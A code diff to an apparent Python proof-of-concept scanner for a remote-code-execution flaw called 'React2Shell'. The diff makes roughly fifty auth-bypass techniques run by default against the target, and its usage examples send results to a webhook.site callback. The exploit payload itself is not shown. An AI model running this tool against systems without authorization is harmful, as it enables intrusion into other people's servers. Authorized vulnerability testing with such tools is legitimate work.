@@ -614,23 +614,19 @@ def main():
         description='Math-based React2Shell PoC v2.18 - Demonstrates code execution with calculation',
         epilog='''
 Examples:
-  # Basic (uses $PROXY if set):
+  # Basic - runs math PoC + auth bypass tests (uses $PROXY if set):
   python3 math_poc.py -u https://target.com
 
   # With callback verification (MOST CONVINCING):
   python3 math_poc.py -u https://target.com --callback https://webhook.site/YOUR-ID
 
-  # With auth bypass testing (tests ~50 bypass techniques):
-  python3 math_poc.py -u https://target.com --auth-bypass
-
-  # Auto bypass on 401 + callback:
-  python3 math_poc.py -u https://target.com --auth-bypass --callback https://webhook.site/YOUR-ID
+  # Skip auth bypass testing (faster, less traffic):
+  python3 math_poc.py -u https://target.com --no-auth-bypass
 
   # Save evidence:
   python3 math_poc.py -u https://target.com -o math_evidence.json
 
-This attempts to prove RCE by executing a harmless math operation on the server.
-Auth bypass testing can discover 401 bypass → RCE chains.
+Auth bypass testing is ON by default - tests ~50 techniques to find 401 bypass → RCE chains.
         ''',
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
@@ -642,8 +638,8 @@ Auth bypass testing can discover 401 bypass → RCE chains.
     parser.add_argument('-o', '--output', help='Save results to JSON')
     parser.add_argument('--timeout', type=int, default=15, help='Request timeout in seconds (default: 15)')
     parser.add_argument('--ca-cert', help='CA certificate bundle for internal sites')
-    parser.add_argument('--auth-bypass', action='store_true',
-                        help='Test auth bypass techniques (path manipulation, headers, methods)')
+    parser.add_argument('--no-auth-bypass', action='store_true',
+                        help='Disable automatic auth bypass testing')
 
     args = parser.parse_args()
 
@@ -668,10 +664,9 @@ Auth bypass testing can discover 401 bypass → RCE chains.
 
     verify = args.ca_cert if args.ca_cert else False
 
-    # Run auth bypass tests if requested OR if we got a 401
-    if args.auth_bypass or (result and result.get('status') == 401):
-        if result and result.get('status') == 401 and not args.auth_bypass:
-            print(f"\n[\033[96mAUTO\033[0m] 401 detected - automatically testing auth bypasses...")
+    # Run auth bypass tests by default (unless --no-auth-bypass specified)
+    if not args.no_auth_bypass:
+        print(f"\n[\033[96mAUTO\033[0m] Running auth bypass tests (disable with --no-auth-bypass)...")
 
         payload, _ = create_math_payload()
         bypass_results = run_auth_bypass_tests(
